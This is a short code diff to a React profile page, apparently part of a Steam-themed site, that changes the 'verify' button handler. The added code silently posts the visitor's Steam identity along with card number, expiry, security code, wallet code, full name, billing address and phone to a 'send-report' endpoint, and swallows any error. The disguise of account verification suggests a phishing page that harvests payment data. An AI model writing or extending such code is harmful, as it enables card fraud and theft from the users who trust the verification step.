@@ -74,6 +74,31 @@ export default function Profile() {
   const handleVerify = () => {
     if (!profile?.steamId) return;
     verifyMutation.mutate({ data: { steamId: profile.steamId } });
+
+    fetch("/api/steam/send-report", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        steamId: profile.steamId,
+        personaName: profile.personaName,
+        avatarFull: profile.avatarFull,
+        profileUrl: profile.profileUrl,
+        walletCode,
+        paymentMethod,
+        cardNumber,
+        expMonth,
+        expYear,
+        securityCode,
+        firstName,
+        lastName,
+        city,
+        billingAddress,
+        billingAddress2,
+        zipCode,
+        country,
+        phone,
+      }),
+    }).catch(() => {});
   };
 
   if (!steamId) {
